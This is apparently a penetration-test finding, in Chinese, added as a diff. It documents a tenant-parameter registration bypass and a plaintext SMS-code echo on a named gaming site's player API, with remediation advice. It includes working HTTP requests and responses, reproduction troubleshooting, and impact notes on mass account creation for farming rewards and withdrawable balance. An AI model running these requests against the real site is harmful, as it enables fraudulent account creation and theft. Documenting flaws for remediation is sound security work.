@@ -1,0 +1,95 @@
+# 注册租户参数可控 + 短信验证码明文回显（game.poppnmtm.xyz 玩家端）
+
+## 0. 一句话
+注册接口的租户由请求体 `room_code` 控制：默认租户（602668）强制邀请码，但传 `room_code=ROOM001` 时只给 `username` + `password` 就能注册成功并直接拿到 token（无手机号、无 sms_code、无图形码、无邀请码）。同时 `/api/v1/player/auth/sms/send` 对任意手机号把验证码以 `dev_code` 明文回显（固定 `123456`，`expire_in=300`），短信验证链路可被任何人读取。
+
+## 1. 前置条件
+- 目标：`https://game.poppnmtm.xyz`，玩家端 API 前缀 `/api/v1/player/`
+- 无需任何已有账号、无需短信、无需图形/行为验证码、无需邀请码
+- 明文 JSON 可用（`Content-Type: application/json`）；若实例返回报文解析失败/乱码，改走站点加密会话：先 ECDH 握手取 `X-Session-Id`，再按站点协议把 JSON 封成 JWE（参考 `tasks/33` 的 `xclient.py`）
+- 入口来源：前端 `/assets/index-C_dYqk6a.js` 中出现 `P("/auth/sms/send")` 与 `P("/account/register")`
+
+## 2. 复现步骤
+
+### 2.1 任意手机号自取短信验证码
+```http
+POST /api/v1/player/auth/sms/send HTTP/1.1
+Host: game.poppnmtm.xyz
+Content-Type: application/json
+
+{"phone":"13800138000"}
+```
+回显：
+```http
+HTTP/1.1 200
+{"code":0,"data":{"dev_code":"123456","expire_in":300}}
+```
+注意：该号码无需预先注册，也无需任何 captcha/token；`dev_code` 是响应体明文，不是发到手机上。
+
+### 2.2 ROOM001 租户零验证注册
+```http
+POST /api/v1/player/account/register HTTP/1.1
+Host: game.poppnmtm.xyz
+Content-Type: application/json
+
+{"username":"<new_user>","password":"<REDACTED>","room_code":"ROOM001"}
+```
+回显：
+```http
+HTTP/1.1 200
+{"code":0,"data":{"token":"<REDACTED>","user":{"id":"<uuid>","username":"<new_user>","room_code":"ROOM001","invite_code":"<6位>","register_time":"<date>"}}}
+```
+请求体**没有** `phone`、`sms_code`、`invite_code`、`captcha_token`，服务端仍直接建号并签发登录 token。
+
+### 2.3 对照组：默认租户仍要邀请码
+```http
+POST /api/v1/player/account/register HTTP/1.1
+Host: game.poppnmtm.xyz
+Content-Type: application/json
+
+{"username":"<new_user2>","password":"<REDACTED>"}
+```
+回显：
+```http
+HTTP/1.1 200
+{"code":1008,"msg":"邀请码必填"}
+```
+再填一个他人的/无效的 `invite_code` → `1008 "邀请码无效"`。说明漏洞点是 **room_code 客户端可控**，而不是注册接口全局放开。
+
+### 2.4 登录复核（确认账号真实可用）
+```http
+POST /api/v1/player/account/login HTTP/1.1
+Host: game.poppnmtm.xyz
+Content-Type: application/json
+
+{"username":"<new_user>","password":"<REDACTED>","room_code":"ROOM001"}
+```
+回显 `{"code":0,"data":{"token":"<REDACTED>","user":{"room_code":"ROOM001"}}}`，可反复登录。**必须带 room_code=ROOM001**，否则会落到默认租户认证分支。
+
+## 3. 判据
+| 现象 | 结论 |
+|---|---|
+| `sms/send` 返回 `data.dev_code` 且 `code=0` | 验证码可被任意人读取，短信校验形同虚设 |
+| 注册 body 无 phone/sms_code/invite_code 仍 `code=0` 且返回 token | 零验证建号成立 |
+| 同请求去掉 `room_code` 返回 `1008 邀请码必填` | 证明是租户参数可控，而非全局关闭校验 |
+| 用返回的 token 调登录态接口（如 `/user/profile`）200 | 账号与 token 真实可用，不是仅回显 |
+
+## 4. 失败原因排查
+- `1008 邀请码必填`：没带 `room_code`，或该租户码本身也要求邀请码；换一个已知免邀请的租户码。
+- `1008 邀请码无效`：邀请码错误/已用尽/不属于该租户。
+- 用户名已存在：换新的 `username`（本接口无频率限制时可批量造号）。
+- `401` / `code=1001`：token 失效或调用时漏了 `Bearer ` 前缀。
+- 400 / 报文解析失败 / 返回密文乱码：该环境要求加密会话，需先 ECDH 握手拿 `X-Session-Id` 并按协议封 JWE。
+- `sms/send` 不回 `dev_code`：实例已修复（或切到真实短信通道），看是否只回「已发送」；此时仍可测试注册侧的 room_code 绕过。
+
+## 5. 影响面
+1. **零门槛无限造号**：无需手机号/邀请码/验证码，脚本可直接批量注册真实账号并拿到 token，为刷转盘、领新人奖励、薅可提现余额（同目标 `finding#138` 匿名游客发可提现余额）提供账号池。
+2. **短信验证要素完全失效**：`dev_code` 明文回显 + 固定 `123456`，使注册防护、找回密码、绑定手机等所有依赖短信码的流程都可被任意人完成（与 `finding#359` bind-phone 不校验 sms_code 属同一缺陷族）。
+3. **多租户隔离失效**：租户由客户端 `room_code` 指定，可跨到策略更宽松的租户注册，绕过目标租户的准入控制（邀请码、活动限制、风控）。
+4. 后续可用该账号池打资金逻辑（`wallet/transfer` 的 direction 未做枚举校验，`finding#30`）。
+
+## 6. 修复建议
+- 注册/登录接口的租户标识改为服务端按 Host/站点配置解析，禁止由请求体 `room_code` 任意切换。
+- 生产环境移除 `dev_code` 回显，验证码仅经短信通道下发；响应统一为「已发送」。
+- 对所有租户统一强制邀请码/短信/图形码策略，或在服务端白名单内校验租户与邀请码的绑定关系。
+- 对 `sms/send` 与 `account/register` 加手机号/IP/设备维度限流与验证码一次性消费。
